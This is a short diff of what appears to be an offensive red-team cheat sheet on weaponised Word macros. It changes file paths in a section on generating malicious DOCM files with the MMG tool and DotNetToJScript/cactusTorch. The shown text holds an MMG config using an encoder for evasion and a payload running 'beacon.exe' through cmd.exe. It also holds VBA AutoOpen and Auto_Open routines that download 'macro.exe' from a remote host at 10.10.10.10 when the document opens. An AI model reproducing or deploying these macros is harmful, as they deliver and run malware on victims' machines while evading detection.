@@ -531,7 +531,7 @@ DotNetToJScript.exeExampleAssembly.dll -l vba -o test.vba -c cactusTorch
 
 ### DOCM - MMG with Custom DL + Exec
 
-1. Custom Download in first Macro to "C:\\Users\\Public\\beacon.exe"
+1. Custom Download in first Macro to "C:\\Users\\<USER>\\beacon.exe"
 2. Create a custom binary execute using MMG
 3. Merge both Macro
 
@@ -547,7 +547,7 @@ python MMG.py configs/generic-cmd.json malicious.vba
  "encodedvars":  {},
  "vars":  [],
  "evasion":  ["encoder"],
- "payload": "cmd.exe /c C:\\Users\\Public\\beacon.exe"
+ "payload": "cmd.exe /c C:\\Users\\<USER>\\beacon.exe"
 }
 ```
 
@@ -569,12 +569,12 @@ Failed:
 End Function
 
 Sub AutoOpen()
-    DownloadFileA "http://10.10.10.10/macro.exe", "C:\\Users\\Public\\beacon.exe"
+    DownloadFileA "http://10.10.10.10/macro.exe", "C:\\Users\\<USER>\\beacon.exe"
 End Sub
 
 
 Sub Auto_Open()
-    DownloadFileA "http://10.10.10.10/macro.exe", "C:\\Users\\Public\\beacon.exe"
+    DownloadFileA "http://10.10.10.10/macro.exe", "C:\\Users\\<USER>\\beacon.exe"
 End Sub
 ```
 
